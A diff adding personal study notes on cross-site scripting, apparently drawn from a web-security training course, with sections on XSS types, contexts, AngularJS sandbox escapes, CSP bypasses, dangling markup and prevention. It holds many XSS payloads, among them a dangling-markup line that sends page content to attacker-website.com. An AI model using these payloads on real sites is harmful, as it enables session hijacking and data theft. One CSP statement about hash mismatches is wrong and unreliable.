@@ -1,0 +1,560 @@
+Cross-Site Scripting
+===================
+
+Cross-site scripting (also known as XSS) is a web security vulnerability that allows an attacker to compromise the interactions that users have with a vulnerable application. It allows an attacker to circumvent the same origin policy, which is desinged to segregate different websites from each other. Cross-site scripting vulnerabilities normally allow an attacker to masquerade as a victim user, to carry out any actions that the user is able to perform, and to access any of the user's data. If the victim user has privileged access withing the application, then the attacker might be able to gain full control over all of the application's functionality and data.
+
+How does XSS Work?
+-----------------
+
+Cross-site scripting works by manipulating a vulnerable web site so that it returns malicisou JS to users. When the malicious code executes inside a victim's browser, the attacker can fully compromise their interaction with the application.
+
+XSS Proof of Concept
+-------------------
+
+We can confirm most kinds of XSS vulnerability by injecting a payload that causes our own browser to execute some arbitrary JS.
+From version 92 onwards (Chrome, July 20th, 2021), cross-origin iframes are prevented from calling alert(). As these are used to construct some of the more advanced XSS attacks, we will sometimes need to use an alternative PoC payload. In this scenario, it is recommended to use the print() function.
+
+Types of XSS Attacks
+-------------------
+
+Reflected Cross-Site Scripting
+-----------------------------
+
+Reflected XSS is the simplest variety of cross-site scripting. It arises when an application receives data in an HTTP request and includes that data withing the immediate response in an unsafe way.
+
+Suppose a website has a search function which receives the user-supplied search term in a URL parameter:
+https://insecure-website.com/search?term=gift
+The application echoes the supplied search term in the response to this URL:
+<p>You searched for: gift</p>
+Assuming the application doesn't perform any other processing of the data, an attacker can construct an attack like this:
+https://insecure-website.com/search?term=<script>/*+Bad+stuff+here...+*/</script>
+This URL results in the following response:
+<p>You searched for: <script>/* Bad stuff here... */</script></p>
+If another user of the application requests the attacker's URL, then the script supplied by the attacker will execute in the victim user's browser, in the context of their session with the application.
+
+Impact of Reflected XSS Attacks
+------------------------------
+If an attacker can control a script that is executed in the victim's browser, then they can typically fully compromise that user. Amongst other things, the attacker can:
+- perform any action within the application that the user can perform
+- view any information that the user is able to view
+- modify any information that the user is able to modify
+- initiate interactions with other application users, including malicious attacks, that will appear to originate from the initial victim user
+There are various means by which an attacker might induce a victim user to make a request that they control, to deliver a reflected XSS attack. These include placing links on a website controlled by the attacker, or on another website that allows content to be generated, or by sending a link in an email, tweet or other message. The attacker could be targeted directly against a known user, or could be an indiscriminate attack against any users of the application.
+The need for an external delivery mechanism for the attack means that the impact of reflected XSS is generally less severe than stored XSS, where a self-contained attack can be delivered within the vulnerable application itself.
+
+Reflected XSS in different contexts
+----------------------------------
+There are many differnt varieties of reflected cross-site scripting. The location of the relfected data within the application's response determines what type of payload is required to exploit it an might also affect the impact of the vulnerability.
+In addition, if the application performs any validation or other processing on the submitted data before it is reflected, this will generally affect what kind of XSS payload is needed.
+
+How to find and test for Reflected XSS Vulnerabilities
+-----------------------------------------------------
+- Test every entry point: test parameters or other data within the URL query string and message body, and the URL file path.
+- Submit random alphanumeric values: for each entry point, submit a unique random value and determine whether the value is reflected in the response. The value should be designed to survive most input validation, so needs to be fairly short and contain only alphanumeric characters.
+- Determine the reflection context: for each location within the response where the random value is reflected, determine its context.
+- Test a candidate payload: based on the context of the reflection, test an initial candidate XSS payload that will trigger JS execution if it is reflected unmodified within the resonse.
+- Test alternative payloads: if the candidate XSS payload was modified by the application, or blocked altogether, then we will need to test alternative payloads and techniques that might deliver a working XSS attack based on the context of the reflection and the type of input validation that is being performed.
+- Test the attack in a browser: finally, if we succeed in finding a payload that appears to work withing Burp Repeater, transfer the attack to a real browser (by pasting the URL into the address bar, or by modifying the request in Burp Proxy's intercept view, and see if the injected JS is indeed executed.
+
+Stored Cross-Site Scripting
+--------------------------
+
+Stored XSS (also known as persistent or second-order XSS) arises when an application receives data from an untrusted source and includes that data within its later HTTP responses in an unsafe way.
+The data in question might be submitted to the application via HTTP requests, or the data might arrive from other untrusted sources.
+Suppose a website allows users to submit comments on blog posts, which are displayed to other users. Users submit comments using an HTTP request like the following:
+POST /post/comment HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 100
+
+postId=3&comment=This+post+was+extremely+helpful.&name=Carlos+Montoya&email=carlos%40normal-user.net
+After this comment has been submitted, any user who visits the blog post will receive the following within the application's response:
+<p>This post was extremely helpful.</p>
+Assumign the application doesn't perform any other processing of the data, an attacker can submit a malicious comment like this:
+<script>/* Bad stuff here... */</script>
+Within the attacker's request, this comment would be URL-encoded as:
+comment=%3Cscript%3E%2F*%2BBad%2Bstuff%2Bhere...%2B*%2F%3C%2Fscript%3E
+Any user who visits the blog post will now receive the following within the applicatoin's response:
+<p><script>/* Bad stuff here... */</script></p>
+The script supplied by the attacker will then execute in the victim user's browser, in the context of their session with the application.
+
+Impact of Stored XSS Attacks
+---------------------------
+If an attacker can control a script that is executed in the victim's browser, then they can typically fully compromise that user. The attacker can carry out any of the actions that are applicable to the impact of reflected XSS vulnerabilities.
+In terms  or exploitability, the key difference between reflected and stored XSS is that a stored XSS vulnerability enables attacks that are self-contained within the application itself. The attacker doesn not need to find an external way of inducing other users to make a particular request containing their exploit. Rather, the attacker places their exploit into the application itself and simply waits for users to encounter it.
+The self contained nature of stored cross-site scripting exploits is particularly relevant in situations where an XSS vulnerability only affects users who are currently logged in to the application. If the XSS is reflected, then the attack must be fortuitously times: a user who is induced to make the attacker's request at a time when they are not logged in will not be compromised. In contrast, if the XSS is stored, then hte user is guaranteed to be logged in at the time they encounter the exploit.
+
+How to find and test for Stored XSS Vulnerabilities
+--------------------------------------------------
+Manually testing for stored XSS vulnerabilities is challenging as we need to test all relevant "entry points" via which attacker-controllable data can enter the application's processing, and all "exit points" at which that data might appear in the application's responses.
+Entry points include:
+- parameters or other data within the URL query string and message body
+- the URL file path
+- HTTP request headers that might not be exploitable in relation to reflected XSS
+- any out-of-band routes via which an attacker can deliver data into the application, the routes that exist depend entirely on the functionality implemented by the application.
+The exit points for stored XSS attacks are all HTTP responses that are returned to any kind of application user in any situation.
+The first step in testing for stored XSS vulnerabilities is to locate the links between entry and exit points, whereby data submitted to an entry point is emitted from an exit point.
+This can be challenging because:
+- data submitted to an entry point could in principle be emitted from any exit point
+- data that is currently stored by the application is often vulnerable to being overwritten due to other actions performed within the application
+A more realistic approach is to work systematically through the data entry points, submitting a specific value into each one, and monitoring the application's responses to detect the cases where the submitted value appears. Particular attention can be paid to relevant application functions, sucha as comments on blog posts. When the submitted value is observed in a response, we need to determine whether the data is indeed being stored across different requests, as opposed to being simply reflected in the immediate response.
+
+DOM-Based Cross-Site Scripting
+-----------------------------
+DOM-based XSS (also known as DOM XSS) arises when an application containing some client-side JS that processes data from an untrusted source in an unsafe way, usually by writing the data back to the DOM.
+This can be data taken, without sanitation, from an attacker-controllable source, and passing it to a sink that supports dynamic code execution, such as eval() or innerHTML. This enables attackers to execute malicious JS, which typically allows them to hijack users' accounts.
+To deliver a DOM-based XSS attack, we need to place data into the source so that it is propagated to a sink and causes execution of arbitrary JS.
+The most common source for DOM XSS is the URL, which typically accessed with the window.location object. An attacker can construct a link to send a victim to a vulnerable page with a payload in the query string and fragment portions of the URL. In certain circumstances, such as when targeting a 404 page or a website runnign PHP, the payload can also be placed in the path.
+
+How to test for DOM-Base Cross-Site Scripting
+--------------------------------------------
+Majority of DOM XSS vulnerabilities can be found quickly and reliably using Burp Suite's web vulnerability scanner.
+
+Testing HTML sinks:
+To test for DOM XSS in an HTML sink, place a random alphanumeric string into the source (such as location.search), then use developer tools to inspect the HTML and find where the string appears. The browser's "View source" option won't work for DOM XSS testing because it doesn't take account of changes that have been performed in the HTML by JS.
+For each location that the string appears within the DOM, we need to identify the context. Based on this context, we need to refine our input to see how it is processed, i.e., if the string appears in double quotes, inject double quotes to the start of the string to see if we can break out of the attribute.
+
+Testing JS execution sinks:
+Testing JS execution sinks for DOM-based XSS is a little harder. With these sinks, out input doesn't necessarily appear anywhere within the DOM, so we cannot search for it. Instead we will need to use the JS debugger to determine whether and how our input is sent to a sink.
+For each potential source, we first need to find cases within the page's JS code where the source is being referenced (can be done using Ctrl+Shift+F in dev tools).
+Once we have found where the source is being read, we can use the JS debugger to add a break point and follow how th source's value is used. We might find that the source gets assigned to other variables. If this is the case, we will need to use the search function again to track these variables and see if they are passed to a sink, and similarly check how to variable is processed once again. Then, we need to refine our input to see if we can deliver a successful XSS attack.
+
+Testing for DOM XSS using DOM Invader:
+Burp Suite Browser provides a built-in DOM Invader extension which identifies and exploits the DOM XSS in the application.
+
+Exploiting DOM XSS with different Sources and Sinks
+--------------------------------------------------
+In principle, a website is vulnerable to DOM-based cross-site scripting if there is an executable path via which data can propagate from source to sink. In practice, different sources and sinks have differing properties and behaviour that can affect exploitability, and determine what techniques are necessary. Additionally, the website's scripts might perform validation or other processing of data that must be accomodated when attempting to exploit a vulnerability.
+The document.write sink works with script elements, so we can use a simple payload, such as:
+document.write('... <script>alert(document.domain)</script> ...');
+However, in some situations the content that is written to document.write includes some surrounding context that we need to take account of in our exploit. For example, we might need to close some existing elements before using our JS payload.
+The innerHTML sink does not accept script elements on any modern browser, nor will svg onload events fire. This means we will need to use alternative elements like img or iframe. Event handlers such as onload and onerror can be used in conjunction with these elements:
+element.innerHTML='... <img src=1 onerror=alert(document.domain)> ...'
+
+Sources and sinks in third-party dependencies
+--------------------------------------------
+Modern web applications are typically built using a number of third-party libraries and frameworks, which often provide additional functions and capabilities for developers.
+
+DOM XSS in jQuery
+If a JS library such as jQuery is being used, look out for sinks that can alter DOM elements on the page. For instance, jQuery's attr() function can change the attributes of DOM elements. If data is read from a user-controlled source like the URL, then passed to the attr() function, then it may be possible to manipulate the value sent to cause XSS, for example, a JS that changes an anchor element's href attribute using data from the URL:
+$(function() {
+	$('#backLink').attr("href",(new URLSearchParams(window.location.search)).get('returnUrl'));
+});
+We can exploit this by modifing the URL so that the location.search source contains a malicious JS URL. After the page's JS applies this malicious URL to the back link's href, clicking on the back link will execute it:
+?returnUrl=javascript:alert(document.domain)
+Another potential sink to look out for is jQuery's $() selector function, which can be used to inject malicious objects into the DOM.
+jQuery used to be extremely popular, and a classic DOM XSS vulnerability was caused by websites using this selector in conjunction with the location.hash source for animations or auto-scrolling to a particular element on the page. This behaviour was often imlemented using a vulnerable hashchange event handler, similar to:
+$(window).on('hashchange', function() {
+	var element = $(location.hash);
+	element[0].scrollIntoView();
+});
+As the hash is user controllable, an attacker could use this to inject an XSS vector into the $() selector sink. More recent versions of jQuery have patched these particular vulnerability by preventing us from injecting HTML into a selector when the input begins witha a hssh character (#). However, we may still find vulnerable code in the wild.
+To actually exploit this classic vulnerability, we will need to find a way to trigger hashchange event without user interaction. One of the simplest ways of doing this is to deliver our exploit via an iframe:
+<iframe src="https://vulnerable-website.com#" onload="this.src+='<img src=1 onerror=alert(1)>'">
+Even newer versions of jQuery can still be vulnerable via the $() selector sink, provided we have full control over its input from a source that doesn't require a # prefix.
+
+DOM XSS in AngularJS
+If a framework like AngularJS is used, it may be possible to execute JS without angle brackets or events. When a site uses ng-app attribute on an HTML element, it will be processed by AngularJS. In this case, AngularJS will execute JS inside double curly braces that can occur directly in HTML or inside attributes.
+{{$on.constructor('alert(1)')()}}
+
+DOM XSS combined with Relfected and Stored Data
+----------------------------------------------
+Some pure DOM-based vulnerabilites are self-contained withing a single page. If a script reads some data from the URL and writes it to a dangerous sink, then the vulnerability is entirely client-side.
+However, sources aren't limited to data that is directly exposed by browsers, they can also originate from the website. For example, websites often reflect URL parameters in the HTML response from the server. This is commonly associated with normal XSS, but it can also lead to reflected DOM XSS vulnerabilities.
+In a reflected DOM XSS vulnerability, the server processes data from the request, and echoes the data into the response. The reflected data might be placed into a JS strings literal, or a data item within the DOM, such as a form field. A script on the page then processes the reflected data in an unsafe way, ultimately writing it to a dangerous sink.
+eval('var data = "reflected string"');
+Some websites may also store data on the server and relfect it elsewhere. In a stored DOM XSS vulnerability, the server receives data from one request, stores it, and then includes the data in a later response. A script within the later response contains a sink which then processes the data in an unsafe way.
+element.innerHTML = comment.author
+
+Which sinks can lead to DOM-XSS vulnerabilities?
+-----------------------------------------------
+Main Sinks:
+document.write()
+document.writeln()
+document.domain
+element.innerHTML
+element.outerHTML
+element.insertAdjacentHTML
+element.onevent
+
+jQuery functions that are also sinks that can lead to DOM-XSS vlnerabilities:
+add()
+after()
+append()
+animate()
+insertAfter()
+insertBefore()
+before()
+html()
+prepend()
+replaceAll()
+replaceWith()
+wrap()
+wrapInner()
+wrapAll()
+has()
+constructor()
+init()
+index()
+jQuery.parseHTML()
+$.parseHTML()
+
+What can XSS be used for?
+------------------------
+
+An attacker who exploits a cross-site scripting vulnerability is typically able to:
+- impersonate or masquerade as the victim user
+- carry out any action that the user is able to perform
+- read any data that the user is able to access
+- capture the user's login credentials
+- perform virtual defacement of the website
+- inject trojan functionanlity into the website
+
+Impact of XSS Vulnerabilities
+----------------------------
+
+Impact generally depends on the nature of the applciation, its functionality and data, and the status of the compromised user.
+
+Exploiting Cross-Site Scripting Vulnerabilities
+----------------------------------------------
+
+document.domain -> a way of explicitly stating which domain the JS is executing on
+
+Exploiting XSS to Steal Cookies
+------------------------------
+Stealing Cookies -> exploit cross-site scripting vulns to send the victim's cookies to our own domain, then manually inject the cookies into the browser and impersonate the victim.
+Limitations of this approach:
+- victim may not be logged in
+- many applications hide their cookies from JS using the HttpOnly flag
+- sessions might be locked to additional factors like the user's IP address
+- the session might time out before we are able to hijack it
+Lab -> requires burp collaborator, but the script i wrote was the same as given in the solution, so lab completed.
+
+Exploiting Cross-Site Scripting to capture passwords
+---------------------------------------------------
+Many users have password managers that auto-fill their passwords. We can take advantabe of this by creating a password input, reading out the auto-filled password, and sending it to our own domain. This technique avoids most of the problems associated with stealing cookies, and can even gain access to every other account where the victim has reused the same password.
+Primary disadvantage -> works only on those who have a password manager that performs password auto-fill.
+Lab -> similar to previous lab, just include an <input type="password" field, with a onchange="send data to our domain script">
+
+Exploiting Cross-Site Scripting to bypass CSRF protections
+---------------------------------------------------------
+By executing arbitrary JS in a victim's browser, XSS allows us to perform a wide range of actions as if we were the vicitm user.
+Some websites allow logged-in users to change their email address without re-entering their password. If we have found an XSS vulnerability on one of these sites, we can exploit it to steal a CSRF token. With this token, we can change the victim's email address to one that we control, then trigger a password reset to gain access to the account.
+CSRF tokens are ineffecticve against XSS because XSS lets attackers read token values directly from responses.
+
+How to find and test for XSS Vulnerabilities
+-------------------------------------------
+
+Vast majority vluns -> BS's web vulnerability scanner
+Manually testing for reflected and stored XSS normally involves submitting some simple unique input (such as a short alphanumeric string) into every point in the application, identifying every location where the submitted input is returned in HTTP responses, and testing each location to individually determine where suitably crafted input can be used to execute arbitrary JS.
+Manually testing for DOM-based XSS arising from URL parameters involves a similar process: placing some simple unique input in the parameter, using the browser's developer tools to serach the DOM for this input, and testing each location to determine whether it is exploitable. However, other types of DOM XSS are harder to detect. To find DOM-based vulnerabilities in non-URL-based input (document.cookie) or non-HTML-based sinks (setTimeout), there is no substitute for revieweing JS code, which can be extremely timeconsuming.
+
+Cross-Site Scripting Contexts
+----------------------------
+
+When testing for reflected or stored XSS, a key task is to identify the XSS context
+- the location within the response where the attacker-controllable data appears
+- any input validation or other processing that is being performed on the data by the application
+
+XSS between HTML tags
+--------------------
+When the XSS context is text between HTML tags, we need to introduce some nwe HTML tags designed to trigger execution of JS.
+examples:
+<script>alert(1)</script>
+<img src=1 onerror=alert(1)>
+Custom tags creation:
+<xss id=x onfocus=alert(document.cookie) tabindex=1>#x
+<svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>Click me</text></a>
+
+XSS in HTML tag attributes
+-------------------------
+When the XSS context is into an HTML tag attribute value, we might sometimes be able to terminate the attribute value, close the tag, and introduce a new one.
+"><script>alert(document.domain)</script>
+More commonly in this situation, angle brackets are blocked or encoded, so our input cannot break out of the tag in which it appears. Provided that we can terminate the attribute value, we can normally introduce a new attribute that creates a scriptable context, such as an event handler.
+example: " autofocus onfocus=alert(document.domain) x="
+Sometimes the XSS context is into a type of HTML tag attribute that itself can create a scriptable context. Here, we can execute JS without needing to terminate the attribute value.
+example: <a href="javascript:alert(document.domain)"> 
+We might encounter websites that encode angle brackets but still allow us to inject attributes. Sometimes, these injections are possible even within tags that don't usually fire events automatically, such as a canonical tag. We can exploit this behaviour by using access keys and user interaction on Chrome. Access keys allow us to provide keyboard shortcuts that reference a specific element. The accesskey attribute allows us to define a letter that, when pressed in combination with other keys, will cause events to fire.
+
+XSS into JavaScript
+------------------
+Wide variety of situations in this case
+
+Terminating the existing script:
+The simplest case, possible to simply close the script tag that is enclosing the existing JS, and introduce some new HTML tags that will trigger execution of JS.
+example:
+<script>
+...
+var input = 'controllable data here';
+...
+</script>
+Then use the following payload to break out of the existing JS and execute our own:
+</script><img src=1 onerror=alert(document.domain)>
+
+Breaking out of a JavaScript string:
+In cases where the XSS context is inside a quoted string literal, it is often possible to break out of the string and execute JS directly. It is essential to repair the script following the XSS context, because any syntax errors there will prevent the whole script from executing.
+Some useful ways to break out of a string literal:
+'-alert(document.domain)-'
+';alert(document.domain)//
+
+Some applications attempt ot prevent input from breaking out of the JS string by escaping any single quote characters with a backslash. A backslash before a character tells the JS parser that the character should be interpreted literally, and not as a special character such as a string terminator. In this situation, applications often make the mistake of failing to escape the backslash character itself. This means that the attacker can use their own backslash character to neutralize the backslash that is added by the application.
+Example:
+Suppose ';alert(document.domain)// gets converted into \';alert(document.domain)//
+\';alert(document.domain)// into \\';alert(document.domain)//
+Here, the first backslash means that the second backslash is interpreted literally, and not as a special character, i.e., the quote is interpreted as a string terminator.
+Some websites make XSS more difficult by restricting which characters we are allowed to use. This can be on the website level or by deploying a WAF that prevents our requests from ever reaching the website. In these situations, we need to experiment with other ways of calling functions which bypass these security measures. One way of doing this is to use the throw statement with an exception handler. This enalbes us to pass arguments to a function without parentheses.
+Example:
+onerror=alert;throw 1
+Lab: https://portswigger.net/research/xss-without-parentheses-and-semi-colons, read blog, take reference from the exploit and construct a URL that throws 1337 error.
+
+Making use of HTML-encoding:
+When the XSS context is some existing JS within a quoted tag attribute, such as an event handler, it is possible to make use of HTML-encoding to work around some input filters.
+When the browser has parsed out the HTML tags and attributes within a response, it will perform HTML-decoding of tag attribute values before they are processed any further. If the server-side application blocks or sanitizes certain characters that are needed for a successful XSS exploit, we can often bypass the input validaiton by HTML-encoding those characters.
+Example:
+XSS context: <a href="#" onclick="... var input='controllable data here'; ...">
+Application blocks or escapes single quote characters,
+Payload: &apos;-alert(document.domain)-&apos;
+&apos; -> represents an apostrophe in HTML.
+
+XSS in JavaScript template literals:
+JavaScript template literals are string that allow embedded JS expressions. The embedded expressions are evaluated and are normally concatenated into the surrounding text. Template literals are encapsulated in backticks instead of normal quotation marks, and embedded expressions are identified using the ${} syntax.
+Example,
+User's display name: document.getElementById('message').innerText = `Welcome, ${user.displayName}.`;
+When the XSS context is into a JS template literal, there is no need to terminate the literal, instead, we simply use the ${} syntax to embed a JS expression that will be executed when the literal is processed.
+Example:
+<script>
+...
+var input = `controllable data here`;
+...
+</script>
+we can use: ${alert(document.domain)}
+
+Client-Side Template Injection
+-----------------------------
+
+Client-side template injection vulnerabilities arise when applications using a client-side template framework dynamically embed user input in web pages. When rendering a page, the framework scans it for template expressions and executes any that it encounters.
+
+What is the AngularJS sandbox?
+-----------------------------
+A mechanism that prevents access to potentially dangerous objects, such as window or document, in AngularJS template expressions. It also prevents access to potentially dangerous properties, such as __proto__. Despite not being considered a security boundary by the AngularJS team, the wider developer community generally thinks otherwise. Although bypassing the sandbox was initially challenging, security researchers have discovered numerous ways of doing so. As a result, it was eventually removed from AngularJS version 1.6. However, many legacy applications still use older versions of AngularJS and may be vulnerable as a result.
+
+How does the sandbox Work?
+-------------------------
+Works by parsing an expression, rewriting the JS, and then using various functions to test whether the rewritten code contains any dangerous objects. For example, the ensureSafeObject() function checks whether a given object references itself. This is one way to detect the window object, for example. The Function constructor is detected in roughly the same way, by checking whether the constructor property references itself.
+The ensureSafeMemberName() function checks each property access of the object and, if it contains dangerous properties such as __proto__ or __lookupGetter__, the object will be blocked. The ensureSafeFunction() function prevents call(), apply(), bind(), or constructor() from being called.
+
+How does the sandbox escape Work?
+--------------------------------
+A sandbox escape involves tricking the sandbox into thinking the malicious expression is benign. The mose well-known escape uses the modified charAt() funciton globally with an expression:
+'a'.constructor.prototype.charAt=[].join
+When it was initialy discovered, AngularJS did not prevent this modification. The attack works by overwriting the function using the [].join method, which causes the charAt() function to return all the characters sent to it, rather than a specific character. Due to the logic of the isIdent() function in AngularJS, it compares what it thinks is a single character against multiple characters. As the first character of the longer string are within the range of the compared characters, the isIdent() function always returns true.
+isIdent = function(ch) {
+    return ('a' <= ch && ch <= 'z' || 'A' <= ch && ch <= 'Z' || '_' === ch || ch === '$');
+}
+isIdent('x9=9a9l9e9r9t9(919)')
+Once the isIdent9) function is fooled, we can inject malicious JS. For example, an expression such as $eval('x=alert(1)') would be allowed because AngularJS treats every character as an identifier. Note that we need to use AngularJS's $eval() function because the overwriting the charAt() funciton will only take effect once the sandboxes code is executed. This technique would then bypass the sandbox and allow arbitrary JS execution.
+
+Constructing an advanced AngularJS sandbox escape
+------------------------------------------------
+A site may prevent us from using double or single quotes. In this situation, we need to use functions such as String.fromCharCode() to generate our characters. Although AngularJS prevents access to the String constructor within an expression, we can get round this by using the constructor property of a string instead. This obviously requires a strint, so to construct an attack like this, we would need to find a way of creating a string without using single or double quotes.
+In a standard sandbox escape, we would use $eval() to execute our JS payload, but in the lab, the $eval() function is undefined. So, we use orderBy filter instead. The typical syntax of it is:
+[123]|orderBy:'Some string'
+| -> filter operation in AngularJS.
+What the code is doing:
+send an array [123] on the left of the orderBy filter on the right. The colon signifies an argument to send to the filter, which in this case is a string. The orderBy filter is normally used to sort an object, but it also accepts an expression, which means we can use it to pass a payload.
+Lab: URL injection using & after search=1&toString().constructor....., think on from here.
+
+How does an AngularJS CSP bypass work?
+-------------------------------------
+Content Security Policy (CSP) bypasses work in a similar way to standard sandbox escapes, but usually involve some HTML injection. When the CSP mode is active in AngularJS, it parses template expressions differently and avoids using the Function constructor. This means that the standard sandbox escape will no longer work.
+Depending on the specific policy, the CSP will block JS events. However, AngularJS defines its own events that can be used instead. When inside an event, AngularJS defines a special $event object, which simply references the browser event object. We can use this object to perform a CSP bypass. On Chrome, there is a special property on the $event/event object call path. This property contains an array of objects that causes the event to be executed. The last property is always the window object, which we can use to perform a sandbox escape. By passing this array to the orderBy filter, we can enumerate the array and use the last element (the window object) to execute a global function, such as alert().
+<input autofocus ng-focus="$event.path|orderBy:'[].constructor.from([1],alert)'">
+Here, the from() function is used, which allows us to convert an object to an array and call a give nfunction (specified in the second argument) on every element of that array. We cannot call the function directly because the AngularJS sandbox would parse the code and detect that the window object is being used to call a function. Using the from() function instead effectively hides the window object form the sandbox, allowing us to inject malicious code.
+
+Bypassing a CSP with and AngularJS sandbox escape
+------------------------------------------------
+Lab -> uses length restriction so the <input> tag above wouldn't work. An alternative we could use is the array.map() function: [1].map(alert)
+map() accepts a function as an argument and will call it for each item in the array. This will bypass the sandbox because the reference to the alert() function is being used without explicitly referencing the window.
+Both these labs seem pretty complex, so i will skip this lab and complete it next time.
+
+How to prevent client-side template injection vulnerabilities
+------------------------------------------------------------
+Same as always, avoid using untrusted user input to generate templates or expressions. If this is not practical, consider filtering out template expression syntax from user input prior to embedding it with client-side templates.
+
+Content Security Policy
+----------------------
+
+CSP is a browser security mechanism that aims to mitigate XSS and some other attacks. It works by restricting resources (such as scripts and images) that a page can load and restricting whether a page can be framed by other pages.
+To enable CSP, a response needs to include an HTTP response header called Content-Security-Policy with a value containing the policy.
+
+Mitigating XSS attacks using CSP
+-------------------------------
+script-src 'self' -> only allow scripts to be loaded from the same origin as the page, changing the 'self' to some website domain will make it so that only the scripts from that domain are allowed
+Care should be taken when allowing scripts from external domains. If there is any way for an attacker to control content that is served from the external domain, then they might be able to deliver an attack. For example, content delivery networks (CDNs) that do not use per-customer URLs, such as ajax.googleapis.com, should not be trusted, because third parties can get content onto their domains.
+In addition to whitelisting specific domains, content security policy also provides two other ways of specifying trusted resources: nonces and hashes:
+- the CSP directive can specify a nonce (a random value) and the same value must be used in the tag that loads a script. If the values do not match, then the script will not be execute. To be effective as a control, the nonce must be securely generated on each page load and not be guessable by an attacker.
+- the CSP directive can specify a hash of contents of trusted script. If the hash of the actual script does not match the value specified in the directive, then the script will execute. If the content of the script ever changes, then we will need to update the hash value that is specified in the directive.
+It is quite common for a CSP to block resources like script. However, many CSPs do allow image requests. This means we can often use img elements to make requests to external servers in order to disclose CSRF tokens, for example.
+Some browsers, such as Chrome, have built-in dangling markup mitigation that will block requests containing certain characters, such as raw, unencoded new lines or angle brackets.
+Some policies are more restrictive and prevent all forms of external requests. However, it is still possible to get round these restrictions by eliciting some user interaction. To bypass this form of policy, we would need to inject an HTML element that, when clicked, will store and send everything enclosed by the injected element to an external server.
+
+Mitigating Dangling Markup Attacks using CSP
+-------------------------------------------
+the img-src 'self' allows images to be loaded from teh same origin only
+img-src https://images.normal-website.com allows only images from a specific domain
+These policies prevent some dangling markup exploits, because an easy way to capture data with no user interaction is using an img tag. However, it will not prevent other exploits, such as those that inject an anchor tag with a dangling href attribute.
+
+Bypassing CSP with Policy Injection
+----------------------------------
+We may encounter a website that reflects input into the actual policy, most likely in a report-uri directive. If the site reflects a parameter that we can contol, we can inject a semicolon to add our own CSP directives. Usually, this report-uri directive is the final one on the list. This means we will need to overwrite existing directives in order to exploit this vulnerability and bypass the policy. Normally, it is not possible to overwrite an existing script-src directive. However, Chrome recently introduced the script-src-elem directive, which allows us to control script elements, but not events. Crucially, this new directive allows us to overwrite existing script-src directives.
+Skipping lab, more like wasn't able to ocmplete it lol.
+
+Protecting agains ClickJaking using CSP
+--------------------------------------
+frame-ancestors 'self' -> allow only the page to be framed by other pages from the same origin
+fram-ancestors 'none' -> prevent framing altogether
+Using content security policy to prevent clickjacking is more flexible than using the X-Frame-Options header because we can specify multiple domains and use wildcards, example:
+frame-ancestors 'self' https://normal-website.com https://*.robust-website.com
+CSP also validates each frame in the parent frame heirarchy, whereas X-Frame-Options only validates the top-level frame
+Using CSP to protect against clickjacking attacks is recommended. Combining this with the X-Frame-Options header can provide protection on older browsers that don't support CSP.
+
+Dangling Markup Injection
+------------------------
+
+Dangling markup injection is a technique for capturing data cross-domain in situations where a full cross-site scripting attack isn't possible.
+Suppose an application embeds attacker-controllabe data into its responses in an unsafe way: <input type="text" name="input" value="CONTROLLABLE DATA HERE
+Supose also that the application does not filter or escapte the > or " characters, then an attacker can use "> to break out of the quoted attribute value and the enclosing tag, and return to an HTML context.
+In this situation, an attacker would naturally attempt to perform XSS. But suppose that a regular XSS attack is not possible, due to input filters, content security policy, or other obstacles. Here, it might still be possible to deliver a dangling markup injection attack using a payload like "><img src='//attacker-website.com?.
+This payload creates an img tag and defines the start of a src attribute containing a URL on the attacker's server. The attacker's payload doesn't close the src attribute, which is left "dangling". When a browser parses the response, it will look ahead until it encounters a single quotation mark to terminate the attribute. Everything up until that character will be treated as being part of the URL and will be sent to the attacker's server within the URL query string. Any non-alphanumeric characters, including newlines, will be URL-encoded.
+The consequence of the attack is that the attacker can capture part of the application's response following the injection point, which might contain sensitive data.
+Any attribute that makes an external request can be used for dangling markup.
+Good lab, had to create a whole exploit script, unlike the previous one liner scripts, check for csrf token, extract value, change variables and then submit.
+
+How to prevent Dangling Markup Attacks
+-------------------------------------
+Use the same general defenses for preventing cross-site scripting, by encoding data on output and validation input on arrival.
+We can also mitigate some dangling markup attacks using content security policy.
+The Chrome browser has decided to tackle dangling markup attacks by preventing tags like img from defining URLs containing raw characters such as angle brackets and newlines.
+
+
+How to prevent XSS
+-----------------
+
+Cross-site scripting prevention can generally be achieved via two layers of defense:
+- encode data on output
+- validate input on arrival
+
+Encode Data on Output
+--------------------
+Encoding should be applied directly before user-controllable data is written to a page, because the context we are writing into determines what kind of encoding we need to use. For example in an HTML context:
+- < converts to &lt;
+- > converts to &gt;
+in JS context:
+- < converts to \u003c
+- > converts to \u003e
+Sometimes we will need to apply multiple layers of encoding, in the correct order. For example, to safely embed user input inside an even handler, we need to deal with both the JS context and the HTML context. So we need to first Unicode-escape the input, and then HTML-encode it:
+<a href="#" onclick="x='This string needs two layers of escaping'">test</a>
+
+Validate Input on Arrival
+------------------------
+Encoding is probably the most important line of XSS defense, but it not sufficient to prevent XSS vulnerabilities in every context. We should also validate the input as strictly as possible at the point when it is first received from a user.
+Input validation should ideally work by blocking invalid input. An alternative approach, of attempting to clean invalid input to make it valid, is more error prone and should be avoided wherever possible.
+
+Whitelisting vs Blacklisting:
+Input validation should generally employ whitelists rather than blacklists.
+
+Allowing "safe" HTML
+-------------------
+Allowing users to post HTML markup should be avoided wherever possible, but sometimes it is a business requirement.
+The classic approach is to try to filter out potentially harmful tags and JS. We can try to implement this using a whitelist of safe tags and attributes, but thanks to discrepancies in browser parsing engines and quirks like mutation XSS, this approach is extremely difficult to implement securely.
+The least bad option is to use JS library that performs filtering and encoding in the user's browser, such as DOMPurify. Other libraries allow users to provide content in markdown format and convert the markdown into HTML. Unfortunaterly, all these libraries have XSS vulnerabilities form time to time, so this is not a perfect solution.
+In addition to JS, other content such as CSS and even regular HTML can be harmful in some situations.
+
+Prevent XSS using a template engine
+----------------------------------
+Many modern websites use server-side template engines such as Twig and Freemarker to embed dynamic content in HTML. These typically define their own escaping system. For example, in Twig, we can use the e() filter, with an argument defining the context:
+{{ user.firstname | e('html') }}
+Some other template engines, such as Jinja and Reach, escape dynamic content by default which effectively prevents most occurences of XSS.
+
+Prevent XSS in PHP
+-----------------
+In PHP there is a built-in function to encode entities called htmlentities. We should call this function to escape out input when inside an HTML context. The function should be called with three arguments:
+- our input string
+- ENT_QUOTES, which is a flag that specifies all quotes should be encoded
+- the character set, which in most cases should be UTF-8
